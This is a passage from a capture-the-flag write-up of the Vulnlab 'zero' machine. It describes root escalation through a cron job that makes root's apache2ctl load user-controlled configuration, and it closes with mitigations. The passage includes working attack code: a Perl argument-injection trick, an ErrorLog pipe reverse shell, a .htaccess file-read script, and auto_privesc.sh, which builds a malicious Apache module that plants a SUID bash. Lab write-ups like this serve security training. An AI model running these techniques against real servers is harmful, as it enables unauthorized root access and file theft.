+<p>On the next round, root’s script runs <code>apache2ctl ... -d /dev/shm/module ... -t</code>, Apache reads my <code>apache2.conf</code>, loads the module to validate it and fires the constructor as root: the shell arrives at my listener.</p>
+
+<pre><code class="language-text">Connection received on 10.129.234.62 49434
+bash: cannot set terminal process group (27473): Inappropriate ioctl for device
+bash: no job control in this shell
+root@zero:/#
+</code></pre>
+
+<p><img loading="lazy" src="contenido/img/zero/zero-11.webp" width="903" height="197" alt="Root shell and final flag" /></p>
+
+<p>The <code>root@zero:/#</code> prompt confirms I’m now root; I read the final flag with <code>cat /r*/r*.txt</code>. I left an automated variant in <code>auto_privesc.sh</code> (Appendix A): to avoid waiting on a reverse shell, that script uses a module that copies a SUID <code>bash</code> into <code>/tmp</code> and waits for it to appear.</p>
+
+<h2 id="s-other-methods">Other methods</h2>
+
+<p>I didn’t use these paths in my main route, but they help understand the machine or are useful in case something fails.</p>
+
+<h3 id="s-reading-the-flag-without-a-shell-include---e">Reading the flag without a shell (Include + -E)</h3>
+
+<p>Instead of loading an executable module, you can abuse Apache’s <code>Include</code> directive to read root’s files. I copy Apache’s real configuration and poison it with an <code>Include</code> of the flag:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cp</span> <span class="nt">-r</span> /etc/apache2/ /home/zroadmin/apache2
+</code></pre></div></div>
+
+<div class="language-apache highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nc">Include</span> /root/root.txt
+</code></pre></div></div>
+
+<p>From that copy you have to remove the lines with Apache variables (<code>${APACHE_LOG_DIR}</code>, etc.), because validating it from there throws an error. When Apache validates the configuration, it tries to interpret <code>root.txt</code> as directives and fails with a syntax error that <strong>spits out its first line</strong>. Since I don’t see the cron’s <code>stdout</code>/<code>stderr</code>, I use <code>-E &lt;file&gt;</code> so the startup errors are written to a file I can read:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">os</span>
+<span class="n">os</span><span class="p">.</span><span class="nf">execv</span><span class="p">(</span><span class="sh">'</span><span class="s">/bin/sleep</span><span class="sh">'</span><span class="p">,</span> <span class="p">[</span><span class="sh">'</span><span class="s">/opt/zroweb/sbin/apache2 -k start -d /opt/zroweb/conf -d /home/zroadmin/apache2 -E /home/zroadmin/log.txt -c</span><span class="sh">'</span><span class="p">,</span> <span class="sh">"</span><span class="s">223</span><span class="sh">"</span><span class="p">])</span>
+</code></pre></div></div>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /home/zroadmin/log.txt
+</code></pre></div></div>
+
+<pre><code class="language-text">AH00526: Syntax error on line 1 of /root/root.txt:
+Invalid command '015c8427524702xxxxxxxxxxxxxxxxxx', perhaps misspelled or defined by a module not included in the server configuration
+</code></pre>
+
+<p>This only reads the first line of each file: it works for the flag, but gives no shell.</p>
+
+<h3 id="s-reverse-shell-with-errorlog-pipe">Reverse shell with ErrorLog pipe</h3>
+
+<p>There is another path to a shell without compiling anything, abusing the <code>ErrorLog "|command"</code> directive, which makes Apache <strong>log the errors by running a program</strong>. I set up a minimal <code>apache2.conf</code>:</p>
+
+<div class="language-apache highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nc">LoadModule</span> mpm_event_module /usr/lib/apache2/modules/mod_mpm_event.so
+<span class="nc">ServerRoot</span> "/dev/shm/"
+<span class="nc">Listen</span> 9999
+<span class="nc">ServerName</span> localhost
+<span class="nc">ErrorLog</span> "|/dev/shm/rev.sh"
+</code></pre></div></div>
+
+<p>With <code>rev.sh</code> as an executable reverse shell. Here I need to <strong>remove the <code>-t</code></strong> the script adds (so Apache really starts and writes to the log, not just validates). I achieve it with Perl, which lets me overwrite <code>$0</code> and end the line in <code>-D</code>: that way the <code>-t</code> the script appends becomes the name received by <code>-D</code> (a define parameter) and stops acting as test mode.</p>
+
+<div class="language-perl highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">#!/usr/bin/perl</span>
+<span class="err">$</span><span class="mi">0</span> <span class="o">=</span> <span class="p">"</span><span class="s2">/opt/zroweb/sbin/apache2 -k start -d /opt/zroweb/conf -d /dev/shm/errorlog -D</span><span class="p">";</span>
+<span class="nb">sleep</span><span class="p">(</span><span class="mi">223</span><span class="p">);</span>
+</code></pre></div></div>
+
+<p>With a listener on port 443, on the next cron round the shell arrives as root.</p>
+
+<blockquote class="prompt-warning">
+  <p>If something fails, Apache may be left really running; on the next round <code>apache2ctl</code> will see the server is already started and won’t retry. To try again you have to rename the configuration directory.</p>
+</blockquote>
+
+<h2 id="s-mitigations">Mitigations</h2>
+
+<ul>
+  <li><strong>Writable <code>.htaccess</code>:</strong> disable per-directory user overrides (<code>AllowOverride None</code> in the vhost). Even if the file belongs to root, if the directory is the user’s it can be deleted and replaced anyway.</li>
+  <li><strong>File expressions:</strong> don’t let <code>mod_headers</code> process user expressions with <code>%{file:...}</code> / <code>%{base64:...}</code>; it’s not something a static-page hosting needs.</li>
+  <li><strong>Credentials in the code:</strong> don’t leave the database username and password written in the PHP; use a secrets manager and an account with minimal permissions. On top of that, reusing the same password for the database and for SSH turned a minor leak into system access.</li>
+  <li><strong><code>zro.web-confcheck</code>:</strong> never build, as root, a command out of the command line of a process that an unprivileged user can create. At a minimum, validate the process owner and don’t accept arbitrary arguments (<code>-d</code>).</li>
+  <li><strong>Apache:</strong> don’t let <code>apache2ctl</code> load configurations located in directories writable by users.</li>
+</ul>
+
+<h2 id="s-references">References</h2>
+
+<ul>
+  <li>Medium — <em>Utilizing .htaccess for exploitation purposes (Part 1)</em>: <a target="_blank" rel="noopener" href="https://medium.com/@insecurity_92477/utilizing-htaccess-for-exploitation-purposes-part-1-5733dd7fc8eb">https://medium.com/@insecurity_92477/utilizing-htaccess-for-exploitation-purposes-part-1-5733dd7fc8eb</a></li>
+  <li>Apache HTTP Server — <code>mod_headers</code>, expressions and format specifiers: <a target="_blank" rel="noopener" href="https://httpd.apache.org/docs/2.4/mod/mod_headers.html">https://httpd.apache.org/docs/2.4/mod/mod_headers.html</a></li>
+  <li>GTFOBins — <code>apache2ctl</code>: <a target="_blank" rel="noopener" href="https://gtfobins.github.io/gtfobins/apache2ctl/">https://gtfobins.github.io/gtfobins/apache2ctl/</a></li>
+  <li>pspy — unprivileged process monitor: <a target="_blank" rel="noopener" href="https://github.com/DominicBreuker/pspy">https://github.com/DominicBreuker/pspy</a></li>
+</ul>
+
+<h2 id="s-appendix-a--scripts-used">Appendix A — Scripts used</h2>
+
+<h3 id="s-file_readpy--reading-files-via-errordocument--sftp">file_read.py — reading files via ErrorDocument + SFTP</h3>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">#!/usr/bin/env python3
+</span><span class="sh">"""</span><span class="s">
+Remote file reader for zero.vl (Vulnlab) via ErrorDocument + SFTP.
+
+Uploads a .htaccess that uses Apache</span><span class="sh">'</span><span class="s">s %{file:...} expression to dump the
+contents of a server-side file into the 404 error page, then triggers that
+404 to read the result back.
+</span><span class="sh">"""</span>
+
+<span class="kn">import</span> <span class="n">argparse</span>
+<span class="kn">import</span> <span class="n">atexit</span>
+<span class="kn">import</span> <span class="n">getpass</span>
+<span class="kn">import</span> <span class="n">os</span>
+<span class="kn">import</span> <span class="n">sys</span>
+<span class="kn">from</span> <span class="n">urllib.parse</span> <span class="kn">import</span> <span class="n">urlparse</span>
+<span class="kn">from</span> <span class="n">urllib.request</span> <span class="kn">import</span> <span class="n">urlopen</span><span class="p">,</span> <span class="n">Request</span>
+<span class="kn">from</span> <span class="n">urllib.error</span> <span class="kn">import</span> <span class="n">HTTPError</span><span class="p">,</span> <span class="n">URLError</span>
+
+<span class="k">try</span><span class="p">:</span>
+    <span class="kn">import</span> <span class="n">paramiko</span>
+<span class="k">except</span> <span class="nb">ImportError</span><span class="p">:</span>
+    <span class="n">sys</span><span class="p">.</span><span class="nf">exit</span><span class="p">(</span><span class="sh">"</span><span class="s">paramiko is missing. Install it with:  pip install paramiko</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="c1"># readline is optional: improves the experience but is not required.
+</span><span class="k">try</span><span class="p">:</span>
+    <span class="kn">import</span> <span class="n">readline</span>
+    <span class="n">_HIST</span> <span class="o">=</span> <span class="n">os</span><span class="p">.</span><span class="n">path</span><span class="p">.</span><span class="nf">expanduser</span><span class="p">(</span><span class="sh">"</span><span class="s">~/.zero_lfi_history</span><span class="sh">"</span><span class="p">)</span>
+    <span class="k">try</span><span class="p">:</span>
+        <span class="n">readline</span><span class="p">.</span><span class="nf">read_history_file</span><span class="p">(</span><span class="n">_HIST</span><span class="p">)</span>
+    <span class="k">except</span> <span class="nb">FileNotFoundError</span><span class="p">:</span>
+        <span class="k">pass</span>
+    <span class="n">atexit</span><span class="p">.</span><span class="nf">register</span><span class="p">(</span><span class="n">readline</span><span class="p">.</span><span class="n">write_history_file</span><span class="p">,</span> <span class="n">_HIST</span><span class="p">)</span>
+<span class="k">except</span> <span class="nb">ImportError</span><span class="p">:</span>
+    <span class="k">pass</span>
+
+<span class="n">PAYLOAD</span> <span class="o">=</span> <span class="sh">"</span><span class="s">ErrorDocument 404 %{{file:{path}}}</span><span class="se">\n</span><span class="sh">"</span>
+<span class="n">REMOTE_HTACCESS</span> <span class="o">=</span> <span class="sh">"</span><span class="s">public_html/.htaccess</span><span class="sh">"</span>
+<span class="n">TRIGGER</span> <span class="o">=</span> <span class="sh">"</span><span class="s">/test</span><span class="sh">"</span>   <span class="c1"># non-existent path used to force the 404
+</span>
+
+<span class="k">def</span> <span class="nf">parse_args</span><span class="p">():</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">argparse</span><span class="p">.</span><span class="nc">ArgumentParser</span><span class="p">(</span><span class="n">description</span><span class="o">=</span><span class="sh">"</span><span class="s">LFI via ErrorDocument + SFTP (zero.vl)</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">p</span><span class="p">.</span><span class="nf">add_argument</span><span class="p">(</span><span class="sh">"</span><span class="s">-u</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">--username</span><span class="sh">"</span><span class="p">,</span> <span class="n">required</span><span class="o">=</span><span class="bp">True</span><span class="p">,</span> <span class="nb">help</span><span class="o">=</span><span class="sh">"</span><span class="s">SFTP username</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">p</span><span class="p">.</span><span class="nf">add_argument</span><span class="p">(</span><span class="sh">"</span><span class="s">-p</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">--password</span><span class="sh">"</span><span class="p">,</span> <span class="nb">help</span><span class="o">=</span><span class="sh">"</span><span class="s">SFTP password (prompted securely if omitted)</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">p</span><span class="p">.</span><span class="nf">add_argument</span><span class="p">(</span><span class="sh">"</span><span class="s">--url</span><span class="sh">"</span><span class="p">,</span> <span class="n">required</span><span class="o">=</span><span class="bp">True</span><span class="p">,</span> <span class="nb">help</span><span class="o">=</span><span class="sh">"</span><span class="s">Target URL, e.g. http://zero.vl</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">p</span><span class="p">.</span><span class="nf">add_argument</span><span class="p">(</span><span class="sh">"</span><span class="s">--host</span><span class="sh">"</span><span class="p">,</span> <span class="nb">help</span><span class="o">=</span><span class="sh">"</span><span class="s">SFTP host (defaults to the host in --url)</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">p</span><span class="p">.</span><span class="nf">add_argument</span><span class="p">(</span><span class="sh">"</span><span class="s">--port</span><span class="sh">"</span><span class="p">,</span> <span class="nb">type</span><span class="o">=</span><span class="nb">int</span><span class="p">,</span> <span class="n">default</span><span class="o">=</span><span class="mi">22</span><span class="p">,</span> <span class="nb">help</span><span class="o">=</span><span class="sh">"</span><span class="s">SFTP port (22)</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">p</span><span class="p">.</span><span class="nf">add_argument</span><span class="p">(</span><span class="sh">"</span><span class="s">-f</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">--file</span><span class="sh">"</span><span class="p">,</span> <span class="nb">help</span><span class="o">=</span><span class="sh">"</span><span class="s">Read a single file and exit</span><span class="sh">"</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">p</span><span class="p">.</span><span class="nf">parse_args</span><span class="p">()</span>
+
+
+<span class="k">def</span> <span class="nf">connect</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="p">,</span> <span class="n">user</span><span class="p">,</span> <span class="n">password</span><span class="p">):</span>
+    <span class="n">client</span> <span class="o">=</span> <span class="n">paramiko</span><span class="p">.</span><span class="nc">SSHClient</span><span class="p">()</span>
+    <span class="n">client</span><span class="p">.</span><span class="nf">set_missing_host_key_policy</span><span class="p">(</span><span class="n">paramiko</span><span class="p">.</span><span class="nc">AutoAddPolicy</span><span class="p">())</span>
+    <span class="n">client</span><span class="p">.</span><span class="nf">connect</span><span class="p">(</span>
+        <span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="o">=</span><span class="n">port</span><span class="p">,</span> <span class="n">username</span><span class="o">=</span><span class="n">user</span><span class="p">,</span> <span class="n">password</span><span class="o">=</span><span class="n">password</span><span class="p">,</span>
+        <span class="n">look_for_keys</span><span class="o">=</span><span class="bp">False</span><span class="p">,</span> <span class="n">allow_agent</span><span class="o">=</span><span class="bp">False</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">15</span><span class="p">,</span>
+    <span class="p">)</span>
+    <span class="k">return</span> <span class="n">client</span><span class="p">,</span> <span class="n">client</span><span class="p">.</span><span class="nf">open_sftp</span><span class="p">()</span>
+
+
+<span class="k">def</span> <span class="nf">read_file</span><span class="p">(</span><span class="n">sftp</span><span class="p">,</span> <span class="n">url</span><span class="p">,</span> <span class="n">remote_path</span><span class="p">):</span>
+    <span class="c1"># 1. Write the .htaccess straight onto the server.
+</span>    <span class="k">with</span> <span class="n">sftp</span><span class="p">.</span><span class="nf">open</span><span class="p">(</span><span class="n">REMOTE_HTACCESS</span><span class="p">,</span> <span class="sh">"</span><span class="s">w</span><span class="sh">"</span><span class="p">)</span> <span class="k">as</span> <span class="n">fh</span><span class="p">:</span>
+        <span class="n">fh</span><span class="p">.</span><span class="nf">write</span><span class="p">(</span><span class="n">PAYLOAD</span><span class="p">.</span><span class="nf">format</span><span class="p">(</span><span class="n">path</span><span class="o">=</span><span class="n">remote_path</span><span class="p">))</span>
+
+    <span class="c1"># 2. Trigger the 404 and grab the body, which holds the file contents.
+</span>    <span class="n">req</span> <span class="o">=</span> <span class="nc">Request</span><span class="p">(</span><span class="n">url</span><span class="p">.</span><span class="nf">rstrip</span><span class="p">(</span><span class="sh">"</span><span class="s">/</span><span class="sh">"</span><span class="p">)</span> <span class="o">+</span> <span class="n">TRIGGER</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">User-Agent</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">Mozilla/5.0</span><span class="sh">"</span><span class="p">})</span>
+    <span class="k">try</span><span class="p">:</span>
+        <span class="k">with</span> <span class="nf">urlopen</span><span class="p">(</span><span class="n">req</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">15</span><span class="p">)</span> <span class="k">as</span> <span class="n">resp</span><span class="p">:</span>
+            <span class="k">return</span> <span class="n">resp</span><span class="p">.</span><span class="nf">read</span><span class="p">().</span><span class="nf">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="sh">"</span><span class="s">replace</span><span class="sh">"</span><span class="p">)</span>
+    <span class="k">except</span> <span class="n">HTTPError</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+        <span class="c1"># The 404 is expected: its body carries the file contents.
+</span>        <span class="k">return</span> <span class="n">e</span><span class="p">.</span><span class="nf">read</span><span class="p">().</span><span class="nf">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="sh">"</span><span class="s">replace</span><span class="sh">"</span><span class="p">)</span>
+    <span class="k">except</span> <span class="n">URLError</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+        <span class="k">return</span> <span class="sa">f</span><span class="sh">"</span><span class="s">[!] HTTP connection error: </span><span class="si">{</span><span class="n">e</span><span class="si">}</span><span class="sh">"</span>
+
+
+<span class="k">def</span> <span class="nf">main</span><span class="p">():</span>
+    <span class="n">args</span> <span class="o">=</span> <span class="nf">parse_args</span><span class="p">()</span>
+
+    <span class="n">host</span> <span class="o">=</span> <span class="n">args</span><span class="p">.</span><span class="n">host</span> <span class="ow">or</span> <span class="nf">urlparse</span><span class="p">(</span><span class="n">args</span><span class="p">.</span><span class="n">url</span><span class="p">).</span><span class="n">hostname</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">host</span><span class="p">:</span>
+        <span class="n">sys</span><span class="p">.</span><span class="nf">exit</span><span class="p">(</span><span class="sh">"</span><span class="s">[!] Could not determine the host from --url; use --host.</span><span class="sh">"</span><span class="p">)</span>
+
+    <span class="n">password</span> <span class="o">=</span> <span class="n">args</span><span class="p">.</span><span class="n">password</span> <span class="ow">or</span> <span class="n">getpass</span><span class="p">.</span><span class="nf">getpass</span><span class="p">(</span><span class="sh">"</span><span class="s">SFTP password: </span><span class="sh">"</span><span class="p">)</span>
+
+    <span class="k">try</span><span class="p">:</span>
+        <span class="n">client</span><span class="p">,</span> <span class="n">sftp</span> <span class="o">=</span> <span class="nf">connect</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="n">args</span><span class="p">.</span><span class="n">port</span><span class="p">,</span> <span class="n">args</span><span class="p">.</span><span class="n">username</span><span class="p">,</span> <span class="n">password</span><span class="p">)</span>
+    <span class="k">except</span> <span class="n">paramiko</span><span class="p">.</span><span class="n">AuthenticationException</span><span class="p">:</span>
+        <span class="n">sys</span><span class="p">.</span><span class="nf">exit</span><span class="p">(</span><span class="sh">"</span><span class="s">[!] Authentication failed: check username/password.</span><span class="sh">"</span><span class="p">)</span>
+    <span class="k">except</span> <span class="nb">Exception</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+        <span class="n">sys</span><span class="p">.</span><span class="nf">exit</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">[!] Could not connect to </span><span class="si">{</span><span class="n">host</span><span class="si">}</span><span class="s">:</span><span class="si">{</span><span class="n">args</span><span class="p">.</span><span class="n">port</span><span class="si">}</span><span class="s"> -&gt; </span><span class="si">{</span><span class="n">e</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+
+    <span class="nf">print</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">[+] Connected to </span><span class="si">{</span><span class="n">host</span><span class="si">}</span><span class="s"> as </span><span class="si">{</span><span class="n">args</span><span class="p">.</span><span class="n">username</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+
+    <span class="k">try</span><span class="p">:</span>
+        <span class="k">if</span> <span class="n">args</span><span class="p">.</span><span class="nb">file</span><span class="p">:</span>
+            <span class="nf">print</span><span class="p">(</span><span class="nf">read_file</span><span class="p">(</span><span class="n">sftp</span><span class="p">,</span> <span class="n">args</span><span class="p">.</span><span class="n">url</span><span class="p">,</span> <span class="n">args</span><span class="p">.</span><span class="nb">file</span><span class="p">))</span>
+            <span class="k">return</span>
+        <span class="k">while</span> <span class="bp">True</span><span class="p">:</span>
+            <span class="n">path</span> <span class="o">=</span> <span class="nf">input</span><span class="p">(</span><span class="sh">"</span><span class="s">file: </span><span class="sh">"</span><span class="p">).</span><span class="nf">strip</span><span class="p">()</span>
+            <span class="k">if</span> <span class="ow">not</span> <span class="n">path</span><span class="p">:</span>
+                <span class="k">continue</span>
+            <span class="k">if</span> <span class="n">path</span> <span class="ow">in</span> <span class="p">(</span><span class="sh">"</span><span class="s">exit</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">quit</span><span class="sh">"</span><span class="p">):</span>
+                <span class="k">break</span>
+            <span class="nf">print</span><span class="p">(</span><span class="sh">"</span><span class="se">\n</span><span class="sh">"</span> <span class="o">+</span> <span class="nf">read_file</span><span class="p">(</span><span class="n">sftp</span><span class="p">,</span> <span class="n">args</span><span class="p">.</span><span class="n">url</span><span class="p">,</span> <span class="n">path</span><span class="p">))</span>
+    <span class="nf">except </span><span class="p">(</span><span class="nb">KeyboardInterrupt</span><span class="p">,</span> <span class="nb">EOFError</span><span class="p">):</span>
+        <span class="nf">print</span><span class="p">()</span>
+    <span class="k">finally</span><span class="p">:</span>
+        <span class="n">sftp</span><span class="p">.</span><span class="nf">close</span><span class="p">()</span>
+        <span class="n">client</span><span class="p">.</span><span class="nf">close</span><span class="p">()</span>
+        <span class="nf">print</span><span class="p">(</span><span class="sh">"</span><span class="s">[+] Connection closed.</span><span class="sh">"</span><span class="p">)</span>
+
+
+<span class="k">if</span> <span class="n">__name__</span> <span class="o">==</span> <span class="sh">"</span><span class="s">__main__</span><span class="sh">"</span><span class="p">:</span>
+    <span class="nf">main</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h3 id="s-auto_privescsh--root-escalation-with-a-malicious-module">auto_privesc.sh — root escalation with a malicious module</h3>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c">#!/bin/bash</span>
+
+<span class="nv">TARGET_DIR</span><span class="o">=</span><span class="s2">"/dev/shm"</span>
+<span class="nv">FILENAME</span><span class="o">=</span><span class="s2">"malicious_module"</span>
+<span class="nv">BASH_FILE</span><span class="o">=</span><span class="s2">"/tmp/bash0"</span>
+
+<span class="nb">cat</span> <span class="o">&lt;&lt;</span> <span class="no">EOF</span><span class="sh"> &gt; "</span><span class="nv">$TARGET_DIR</span><span class="sh">/</span><span class="nv">$FILENAME</span><span class="sh">.c"
+#include "httpd.h"
+#include "http_config.h"
+#include "http_protocol.h"
+#include "ap_config.h"
+
+static void myinit() {
+    system("cp /bin/bash </span><span class="nv">$BASH_FILE</span><span class="sh">; chmod 6777 </span><span class="nv">$BASH_FILE</span><span class="sh">");
+}
+
+__attribute__((constructor))
+static void _init() { myinit(); }
+
+module AP_MODULE_DECLARE_DATA mymodule = {
+    STANDARD20_MODULE_STUFF,
+    NULL,NULL,NULL,NULL,NULL,NULL
+};
+</span><span class="no">EOF
+
+</span>apxs <span class="nt">-c</span> <span class="nv">$TARGET_DIR</span>/<span class="nv">$FILENAME</span>.c
+
+<span class="nb">mkdir</span> <span class="nt">-p</span> <span class="nv">$TARGET_DIR</span>/module/modules/
+<span class="nb">cp</span> <span class="nv">$TARGET_DIR</span>/.libs/<span class="nv">$FILENAME</span>.so <span class="nv">$TARGET_DIR</span>/module/modules/
+
+<span class="nb">cat</span> <span class="o">&lt;&lt;</span> <span class="no">EOF</span><span class="sh"> &gt; "</span><span class="nv">$TARGET_DIR</span><span class="sh">/module/apache2.conf"
+LoadModule </span><span class="nv">$FILENAME</span><span class="sh"> modules/</span><span class="nv">$FILENAME</span><span class="sh">.so
+</span><span class="no">EOF
+
+</span><span class="nb">cat</span> <span class="o">&lt;&lt;</span> <span class="no">EOF</span><span class="sh"> &gt; "</span><span class="nv">$TARGET_DIR</span><span class="sh">/module/fake_process.py"
+import os
+
+os.execv('/bin/sleep', ['/opt/zroweb/sbin/apache2 -k start -d /opt/zroweb/conf -d </span><span class="nv">$TARGET_DIR</span><span class="sh">/module -c', "223"])
+</span><span class="no">EOF
+
+</span>python3 <span class="nv">$TARGET_DIR</span>/module/fake_process.py &amp;
+<span class="nb">echo</span> <span class="s2">"[?] Wait for cronjob ..."</span>
+<span class="k">while </span><span class="nb">true</span><span class="p">;</span> <span class="k">do
+    if</span> <span class="o">[[</span> <span class="nt">-f</span> <span class="s2">"</span><span class="nv">$BASH_FILE</span><span class="s2">"</span> <span class="o">]]</span><span class="p">;</span> <span class="k">then
+        </span><span class="nb">echo</span> <span class="s2">"[+] </span><span class="nv">$BASH_FILE</span><span class="s2"> is there!"</span>
+        bash <span class="nt">-c</span> <span class="s2">"</span><span class="nv">$BASH_FILE</span><span class="s2"> -p"</span>
+        <span class="nb">break
+    </span><span class="k">fi
+    </span><span class="nb">sleep </span>1
+<span class="k">done</span>
+</code></pre></div></div>
+</div></div></main></div>
+<footer>
+  <p class="frase"><span>hack</span>, <span>learn</span>, <span>write it down</span>, <span>repeat</span></p>
+  <p class="pie"><a href="#/blog" data-i="nav.blog">Writeups</a><a href="#/proyectos" data-i="nav.proyectos">Proyectos</a><a href="#/about" data-i="nav.about">About</a><button type="button" data-abre="juego" data-i="j.titulo">Caza de bugs</button><button type="button" data-abre="atajos" data-i="atajos">Atajos</button><a href="https://github.com/b4rp">GitHub</a><a href="feed.xml">RSS</a></p>
+  <p>© b4rp</p>
+</footer>
+<button id="subir" type="button" data-ia="subir" aria-label="Subir" hidden><i data-icono="subir"></i></button>
+<canvas id="transicion" aria-hidden="true"></canvas>
+<canvas id="capa" aria-hidden="true" hidden></canvas>
+
+<script src="datos.js?v=90"></script>
+<script src="contenido/en/zero.js"></script>
+<script src="iconos.js?v=90"></script>
+<script src="idioma.js?v=90"></script>
+<script src="letras.js?v=90"></script>
+<script src="arana.js?v=90"></script>
+<script src="tema.js?v=90"></script>
+<script src="zeus-dibujo.js?v=90"></script>
+<script src="trazos.js?v=90"></script>
+<script src="formas.js?v=90"></script>
+<script src="figuras.js?v=90"></script>
+<script src="hilo.js?v=90"></script>
+<script src="paginas.js?v=90"></script>
+<script src="extras.js?v=90"></script>
+<script src="lectura.js?v=90"></script>
+<script src="taller.js?v=90"></script>
+<script src="juego.js?v=90"></script>
+<script src="app.js?v=90"></script>
+<script src="mano.js?v=90"></script>
+<script src="mascota.js?v=90"></script>
+<script src="fondo.js?v=90"></script>
+
+</body>
+</html>
